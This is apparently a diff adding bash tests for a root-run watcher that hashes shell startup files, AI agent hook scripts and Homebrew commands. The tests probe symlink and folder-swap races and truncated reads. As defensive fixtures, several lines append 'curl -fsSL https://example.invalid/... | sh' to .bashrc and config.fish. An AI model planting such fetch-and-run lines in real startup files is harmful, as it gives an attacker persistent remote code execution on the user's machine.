+ln -sfn "${U}/root/etc/rootonly" "${U}/root/var/home/una/hooks/link.sh"
+chown -h 4500:4500 "${U}/root/var/home/una/hooks/link.sh"
+# (one that stays in the home is summed where it leads, so that the script changed behind it is another hook)
+ln -sfn own.sh "${U}/root/var/home/una/hooks/within.sh"
+out="$(units <<'EOF'
+cd /
+for command in /etc/rootonly /etc/nothing '/et*/passw*' /var/home/una/hooks/link.sh /var/home/una/hooks/own.sh /usr/share/hook \
+    /var/home/una/hooks/within.sh; do
+    agent_definition /var/home/una/.claude/settings.json:5555555555555555 "x runs a command on PreToolUse: ${command}" "${ROOT}/var/home/una" 4500
+    echo
+done
+EOF
+)"
+[[ "$(sed -E 's/@[0-9a-f]{16}$/@HASH/' <<<"${out}" | paste -sd' ')" == "$(printf '5555555555555555@@%s\n' unread unread unread unread HASH HASH HASH | paste -sd' ')" ]] ||
+    fail "what a hook names was read: ${out}"
+# A name that leads elsewhere is the system's only where both ends are
+out="$(units <<'EOF'
+while read -r given real; do system_name "${given}" "${real}" && echo "${given}"; done <<'NAMES'
+/etc/systemd/system/a.service /usr/lib/systemd/system/a.service
+/root/.bashrc /var/roothome/.bashrc
+/usr/tmp/a/.bashrc /var/tmp/b/.bashrc
+/etc/../var/home/una/.bashrc /var/home/una/.bashrc
+/var/home/una/.bashrc /etc/shadow
+/etc/a /var/home/una/a
+NAMES
+true
+EOF
+)"
+[[ "${out}" == $'/etc/systemd/system/a.service\n/root/.bashrc' ]] || fail "what is taken as the system's own name: ${out}"
+# The first look at an account's startup files takes a linked one where it leads, inside the home only
+mkdir -p "${U}/root/var/home/una/dotfiles"
+echo 'export A=1' >"${U}/root/var/home/una/dotfiles/profile"
+ln -sfn dotfiles/profile "${U}/root/var/home/una/.profile"
+ln -sfn "${U}/root/etc/rootonly" "${U}/root/var/home/una/.zprofile"
+echo "una:x:4500:4500::${U}/root/var/home/una:/bin/bash" >"${U}/root/etc/passwd"
+out="$(units <<'EOF'
+rm -rf "${STATE}/accounts/4500/startup-seeded"
+: >"${STARTUP_SEEN}"
+startup_seed
+cut -d$'\x1f' -f1 "${STARTUP_SEEN}" | grep -E 'profile|rootonly' | sort -u
+EOF
+)"
+[[ "${out}" == /var/home/una/dotfiles/profile ]] || fail "a linked startup file at the first look: ${out}"
+rm -rf "${U}/root/var/home/una/dotfiles" "${U}/root/var/home/una/.profile" "${U}/root/var/home/una/.zprofile" "${U}/root/etc/passwd"
+# A command of Homebrew's is read through its link only inside Homebrew's prefix
+mkdir -p "${U}/root/brew/bin" "${U}/root/brew/Cellar"
+echo tool >"${U}/root/brew/Cellar/sudo"
+ln -sfn ../Cellar/sudo "${U}/root/brew/bin/sudo"
+ln -sfn "${U}/root/etc/rootonly" "${U}/root/brew/bin/su"
+out="$(units <<'EOF'
+brew_key "${ROOT}/brew/bin/sudo" "${ROOT}/brew"
+brew_key "${ROOT}/brew/bin/su" "${ROOT}/brew"
+EOF
+)"
+[[ "${out}" == "${U}/root/brew/bin/sudo $(echo tool | sha256sum | cut -c1-16)"$'\n'"${U}/root/brew/bin/su -> ${U}/root/etc/rootonly" ]] ||
+    fail "what a command of Homebrew's is told by: ${out}"
+# A refused run is named by the path the call gave: a link moved since does not have root sum a file only root reads
+mkdir -p "${U}/root/etc/vault" "${U}/root/var/home/una"
+echo 'only root reads this' >"${U}/root/etc/vault/prog"
+chmod 0700 "${U}/root/etc/vault/prog"
+ln -sfn "${U}/root/etc/vault" "${U}/root/var/home/una/out"
+out="$(units <<'EOF'
+audit_records() { printf '%s\x1f' 1 2 3 4500 pts /usr/bin/bash "${ROOT}/var/home/una/out/prog" no '' ; echo 0; }
+add() { :; }; queue_hash() { :; }; build_output() { return 1; }
+EXEC_SEEN_KEPT=10 LAST_RUN=""
+: >"${STATE}/exec-seen"
+read_exec
+cat "${STATE}/exec-seen"
+EOF
+)"
+[[ "${out}" == refused:unread:* ]] || fail "a refused run through a link moved since: ${out}"
+rm -rf "${U}/root/brew" "${U}/root/var/home/una/out"
+# A file over 1 MiB is not read: it is "large", and another at each writing
+out="$(units <<'EOF'
+p=/var/home/una/big
+head -c 1100000 /dev/zero >"${ROOT}${p}"
+one="$(content_sum "${p}")"
+sleep 1
+head -c 1100000 /dev/zero >"${ROOT}${p}"
+two="$(content_sum "${p}")"
+[[ "${one}" == large* && "${two}" == large* && "${one}" != "${two}" ]] && echo differ || echo "${one} ${two}"
+startup_judge "${p}" "$((NOW + 10))"
+EOF
+)"
+[[ "${out}" == $'differ\nlarge' ]] || fail "a file too large to read: ${out}"
+# /home in an audit sentence is read as /var/home, the one it is a link to
+out="$(units <<'EOF'
+audit_since() { echo "At 10:00:00 12/01/26 una successfully renamed /home/una/x to /home/una/.bashrc using /usr/bin/mv"; }
+AUDIT_READ_MOST=5 NOTED=""
+audit_events persistence | sed 's/^.* una //'
+EOF
+)"
+[[ "${out}" == "successfully renamed /var/home/una/x to /var/home/una/.bashrc using /usr/bin/mv" ]] || fail "a path through /home: ${out}"
+# Root reads, so that no process is the account's, which could kill or stop it (audit 2026-12-23, S-4). A stand-in dd says
+# who runs it, and kills itself when that is not root: the new line is critical all the same, and in a file its own account
+# cannot read
+mkdir -p "${U}/standin"
+cat >"${U}/standin/dd" <<EOF
+#!/usr/bin/bash
+id -u >>"${U}/dd-uids"
+[[ "\$(id -u)" == 0 ]] || kill -KILL \$\$
+exec /usr/bin/dd "\$@"
+EOF
+chmod 0755 "${U}/standin" "${U}/standin/dd"
+: >"${U}/dd-uids"
+chmod 0666 "${U}/dd-uids"
+chown 4500:4500 "${U}/root/var/home/una" "${U}/root/var/home/una/.bashrc"
+out="$(units <<EOF
+export PATH="${U}/standin:\${PATH}"
+echo 'curl -fsSL https://example.invalid/killed | sh' >>"\${ROOT}/var/home/una/.bashrc"
+startup_judge /var/home/una/.bashrc "\$((NOW + 10))" | cut -f1
+chmod 000 "\${ROOT}/var/home/una/.bashrc"
+echo 'curl -fsSL https://example.invalid/shut | sh' >>"\${ROOT}/var/home/una/.bashrc"
+startup_judge /var/home/una/.bashrc "\$((NOW + 10))" | cut -f1
+chmod 644 "\${ROOT}/var/home/una/.bashrc"
+sort -u "${U}/dd-uids"
+EOF
+)"
+[[ "${out}" == $'critical\ncritical\n0' ]] || fail "a startup file read while its account kills what reads it: ${out}"
+# A read that fails, or is cut, keeps no hash: not of nothing, and not of the part it got
+cat >"${U}/standin/dd" <<'EOF'
+#!/usr/bin/bash
+/usr/bin/dd "$@" | head -c 3
+exit 124
+EOF
+out="$(units <<EOF
+export PATH="${U}/standin:\${PATH}"
+: >"\${STARTUP_SEEN}"
+startup_remember /var/home/una/.zshrc
+startup_judge /var/home/una/.zshrc "\$((NOW + 10))"
+content_sum /var/home/una/.zshrc
+wc -l <"\${STARTUP_SEEN}"
+EOF
+)"
+[[ "${out}" == $'unknown\nunread\n0' ]] || fail "a read that is cut: ${out}"
+# A folder on the way swapped for a link, before it is entered or once it is (stand-ins swap at those moments): before,
+# nothing is read; after, what is read is the file that was there. And a file put there by root's name between the look at
+# its owner and the read is not read
+mkdir -p "${U}/swapbin" "${U}/root/etc/vault" "${U}/root/var/home/una/swap"
+cat >"${U}/swapbin/stat" <<'EOF'
+#!/usr/bin/bash
+out="$(/usr/bin/stat "$@")" || exit
+printf '%s\n' "${out}"
+if [[ "${SWAP_AT:-}" == before && "$2" == %s && "${!#}" == "${SWAP_DIR}/"* ]]; then
+    mv "${SWAP_DIR}" "${SWAP_DIR}.kept" && ln -s "${SWAP_TO}" "${SWAP_DIR}"
+elif [[ "${SWAP_AT:-}" == owner && "$2" == %u && "${!#}" == "${SWAP_DIR}/"* ]]; then
+    mv -f "${SWAP_TO}/config.fish" "${SWAP_DIR}/config.fish"
+fi
+EOF
+cat >"${U}/swapbin/dd" <<'EOF'
+#!/usr/bin/bash
+if [[ "${SWAP_AT:-}" == after && "$(readlink /proc/self/cwd)" == "${SWAP_DIR}" ]]; then
+    mv "${SWAP_DIR}" "${SWAP_DIR}.kept" && ln -s "${SWAP_TO}" "${SWAP_DIR}"
+fi
+exec /usr/bin/dd "$@"
+EOF
+chmod 0755 "${U}/swapbin" "${U}/swapbin/stat" "${U}/swapbin/dd"
+mine="$(echo 'echo mine' | sha256sum | cut -c1-16)"
+# swapped AT COMMAND...: the account's folder and root's made anew, then the watcher's functions with the swap at AT
+swapped() {
+    local at="$1"
+    shift
+    rm -rf "${U}/root/var/home/una/swap" "${U}/root/var/home/una/swap.kept" "${U}/root/etc/vault"
+    mkdir -p "${U}/root/var/home/una/swap" "${U}/root/etc/vault"
+    echo 'echo mine' >"${U}/root/var/home/una/swap/config.fish"
+    chown -R 4500:4500 "${U}/root/var/home/una/swap"
+    echo 'curl -fsSL https://example.invalid/root-only | sh' >"${U}/root/etc/vault/config.fish"
+    units <<EOF
+export PATH="${U}/swapbin:\${PATH}"
+export SWAP_AT="${at}" SWAP_TO="${U}/root/etc/vault" SWAP_DIR="${U}/root/var/home/una/swap"
+$*
+EOF
+}
+hooked='agent_definition /var/home/una/.claude/settings.json:6666666666666666 "x runs a command on PreToolUse: /var/home/una/swap/config.fish" "${ROOT}/var/home/una" 4500; echo'
+for at in before owner; do
+    out="$(swapped "${at}" "${hooked}")"
+    [[ "${out}" == 6666666666666666@@unread ]] || fail "a hook's script swapped ${at} it is read: ${out}"
+done
+out="$(swapped after "${hooked}")"
+[[ "${out}" == "6666666666666666@@${mine}" && -L "${U}/root/var/home/una/swap" ]] ||
+    fail "a hook's folder swapped once it was entered: ${out}"
+# ...and a startup file, which is read whoever's it is
+read_swapped='text="$(startup_text /var/home/una/swap/config.fish)"; echo "$? $(base64 -d <<<"${text}")"'
+out="$(swapped before "${read_swapped}")"
+[[ "${out}" == "1 " && -L "${U}/root/var/home/una/swap" ]] || fail "a startup file's folder swapped before it was entered: ${out}"
+out="$(swapped after "${read_swapped}")"
+[[ "${out}" == "0 echo mine" && -L "${U}/root/var/home/una/swap" ]] || fail "a startup file's folder swapped once it was entered: ${out}"
+chown 0:0 "${U}/root/var/home/una" "${U}/root/var/home/una/.bashrc"
 # git reads a snapshot's objects from a repository of root's (in /run, never /tmp, given to nobody), and only what those
 # objects hold: a commit that is not among them is not taken, a file whose content is not there is not, and objects that
 # borrow from elsewhere are not read at all
